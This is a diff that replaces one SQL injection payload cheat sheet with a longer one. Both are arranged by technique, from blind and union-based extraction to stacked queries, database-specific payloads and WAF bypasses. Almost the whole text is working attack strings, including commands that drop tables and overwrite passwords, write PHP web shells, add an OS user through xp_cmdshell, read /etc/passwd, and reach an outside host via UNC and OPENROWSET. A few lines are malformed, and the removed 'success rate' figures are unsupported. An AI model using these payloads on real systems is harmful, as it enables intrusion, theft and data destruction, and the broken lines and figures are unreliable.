@@ -1,103 +1,169 @@
-# SQL-INJECTION-BASIC
-
- Universal/Boolean-Based (95% success rate)
+1. Basic Detection & Boolean-Based Blind
 
 
 
-1. `' OR 1=1--`
-2. `' OR '1'='1'--`
-3. `') OR ('1'='1'--`
-4. `" OR 1=1--`
-5. `1' OR '1'='1'--`
-6. `admin'--`
-7. `' OR ''='`
-8. `1 OR 1=1`
-9. `' OR 1=1#`
-10. `') OR 1=1--`
+# Error-based (force errors)
+' OR 1=1--
+" OR 1=1--
+') OR 1=1--
+1' ORDER BY 1--
+1' ORDER BY 999--
 
- **Time-Based Blind (90% success rate)**
-1' AND IF(1=1,SLEEP(5),0)--
-1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
-1" AND 1=1 AND SLEEP(5)--
-1' WAITFOR DELAY '00:00:05'--
-1'; SELECT pg_sleep(5)--
-1' AND DBMS_PIPE.RECEIVE_MESSAGE(CHR(99)||CHR(99),5)=1--
-1' AND (SELECT COUNT(*) FROM sysobjects)>0 AND SLEEP(5)--
+# Boolean blind (true/false responses)
+' AND 1=1--
+' AND 1=2--
+' AND SUBSTRING(user(),1,1)='r'--
+' AND ASCII(SUBSTRING(database(),1,1))>64--
 
+# Time-based blind
+' AND IF(1=1,SLEEP(5),0)--
+' AND (SELECT * FROM (SELECT SLEEP(5))a)--
+'; WAITFOR DELAY '0:0:5'--
+2. Union-Based Exploitation
 
 
 
- **Union-Based (85% success rate)**
-' UNION SELECT NULL--
+# Determine columns
 ' UNION SELECT 1,2,3--
-1' UNION SELECT 1,user(),version()--
-' UNION ALL SELECT NULL,NULL--
-1' UNION SELECT table_name,NULL FROM information_schema.tables--
-' UNION SELECT username,password FROM users--
-1' UNION ALL SELECT NULL,@@version--
+' ORDER BY 1--
+' ORDER BY 999-- (error = max columns)
+
+# Database info
+' UNION SELECT 1,database(),user()--
+' UNION SELECT 1,@@version,schema_name FROM information_schema.schemata--
+
+# MySQL tables/columns
+' UNION SELECT 1,table_name,column_name FROM information_schema.columns--
+
+# MSSQL
+' UNION SELECT 1,name,0 FROM sysobjects--
+' UNION SELECT 1,name,col.name FROM sysobjects,syscolumns WHERE sysobjects.id=syscolumns.id--
+
+# PostgreSQL
+' UNION SELECT 1,tablename,columnname FROM pg_tables t, pg_class c, pg_attribute a WHERE t.tablename=c.relname AND c.oid=a.attrelid--
+3. Stacked Queries (MySQL/MSSQL/PostgreSQL)
 
 
 
-
- **Database-Specific Payloads**
-
-### **MySQL (Most Common)**
-1' AND SUBSTRING(@@version,1,1)='5'--
-1' UNION SELECT database(),user(),@@version--
-1' AND LOAD_FILE('/etc/passwd')--
-' UNION SELECT 1,LOAD_FILE('/etc/passwd'),3--
+'; DROP TABLE users;--
+'; UPDATE users SET password='hacked' WHERE id=1;--
+'; SELECT * INTO OUTFILE 'C:/shell.php'--
+'; DECLARE @qry NVARCHAR(99);SET @qry='\\192.168.1.100\share\c.txt';EXEC master.dbo.xp_cmdshell @qry--
+4. Advanced Payloads
+Out-of-Band (DNS/HTTP)
 
 
 
+# DNS
+' AND (SELECT LOAD_FILE(0x3a302e302e302e30))--
 
- **PostgreSQL**
-1; SELECT pg_sleep(5)--
-1' UNION SELECT version(),current_database(),user--
-1' AND 1=(SELECT 1 FROM pg_sleep(5))--
-
-
-
-
- **MSSQL**
-1'; WAITFOR DELAY '0:0:5'--
-1' EXEC('master..xp_cmdshell')--
-' UNION SELECT @@version,@@servername,1--
-1'; DECLARE @x VARCHAR(99);SET @x=CAST(DB_NAME() AS VARCHAR(99));WAITFOR DELAY '0:0:5'--
+# HTTP (MySQL)
+' UNION SELECT 1,LOAD_FILE(CONCAT('\\\\',(@@datadir,'\\1.php')))-- 
+Second-Order SQLi
 
 
 
-
- **Oracle**
-1' AND 1=UTL_INADDR.GET_HOST_NAME((SELECT UTL_INADDR.GET_HOST_ADDRESS('1.1.1.1')),5)--
-' UNION SELECT banner,table_name,NULL FROM all_tab_columns--
-
+# Register: '); DROP TABLE users; --
+# Login trigger: '; EXEC sp_... --
+Blind Extractors (1 char at a time)
 
 
 
-  **Error-Based (Advanced)**
-' CONVERT(INT,(SELECT @@version))--
-1' AND EXTRACTVALUE(1,concat(0x7e,(SELECT @@version),0x7e))--
-1' AND UPDATEXML(1,CONCAT(0x7e,(SELECT @@version),0x7e),1)--
+# MySQL
+AND ASCII(SUBSTRING((SELECT database()),1,1))>64
+AND LENGTH((SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 0,1))=5
+
+# MSSQL (bitwise)
+AND 1=CAST((SELECT SUBSTRING(@@version,1,1)) AS int)
+
+# PG
+AND ord(substring((SELECT version()),1,1))>64
+5. Database-Specific Payloads
+MySQL
 
 
 
+# Version info
+' UNION SELECT @@version,@@hostname,user()--
 
- **Stacked Queries (Command Execution)**
-1; DROP TABLE users--
-1'; UPDATE users SET password='hacked' WHERE id=1--
-1'; INSERT INTO users VALUES('admin','hacked')--
-1; SELECT * FROM users INTO OUTFILE '/var/www/files/hacked.txt'--
+# Load data
+' UNION SELECT LOAD_FILE('/etc/passwd')--
+' INTO OUTFILE '/var/www/shell.php'--
 
-
-
-
- **Bypass Filters/WAF**
-'/**/OR/**/1=1--
-1\' OR \'1\'=\'1\'--
-%27%20OR%20%271%27%3D%271
-1 AND 1=0 UNION ALL SELECT 'admin','hacked'
-' OR 1 GROUP BY username HAVING 1=1--
-1" OR "1"="1"
+# Functions
+HEX(),UNHEX(),CONCAT(),CHAR(),SLEEP(),BENCHMARK()
+MSSQL
 
 
 
+# XP Commands
+'; EXEC xp_cmdshell 'net user hacker pass /add';--
+
+# OpenRowset
+'; DECLARE @x INT; SELECT @x=1; WHILE(@x>0) BEGIN SELECT * FROM OPENROWSET('SQLOLEDB','trusted_connection=yes;data source=tcp:192.168.1.100;','exec sp_who') AS T1; SELECT @x=@x-1 END; --
+
+# Registry
+'; EXEC xp_regwrite 'HKEY_LOCAL_MACHINE','SOFTWARE\foo','bar','REG_SZ','value';--
+PostgreSQL
+
+
+
+# Version/Users
+' UNION SELECT version(),current_user--
+
+# File read
+' UNION SELECT pg_read_file('/etc/passwd',0,1000)--
+
+# Commands
+'; COPY (SELECT '<?php system($_GET["cmd"]); ?>') TO '/var/www/shell.php';--
+Oracle
+
+
+
+# Version
+' UNION SELECT banner FROM v$version--
+
+# File read
+' UNION SELECT UTL_FILE.FREAD('/etc/passwd',1000) FROM dual--
+
+# OS Command
+' AND (SELECT UTL_INADDR.GET_HOST_ADDRESS('10.0.0.1') FROM DUAL)=1--
+6. Bypass Techniques
+WAF Evasion
+
+
+
+# Case variation
+UnIoN SeLeCt
+uNiOn/**/sElEcT
+
+# Comments
+' UNION/**/SELECT 1,2--
+' UN/**/ION SELECT 1,2--
+' UNION SEL/**/ECT 1,2--
+
+# Encoding
+' UNION SELECT CHAR(49),CHAR(50)--
+' UNION SELECT 0x312c32--
+
+# Whitespace
+'<|>UNION<|>|SELECT<|>|1--
+'/**/UNION/**/SELECT/**/1--
+
+# Tail/Head
+admin' UNION SELECT...
+1 UNION SELECT... WHERE id=1
+Filter Bypasses
+
+
+
+# Double encoding
+%27 OR 1=1--
+%2527 OR 1=1--
+
+# String concatenation
+' OR ''='' OR ''
+CONCAT('OR','1=1')
+
+# Functions
+(SELECT * FROM users WHERE id=1 AND 1=CAST((SELECT table_name FROM information_schema.tables) AS INT))
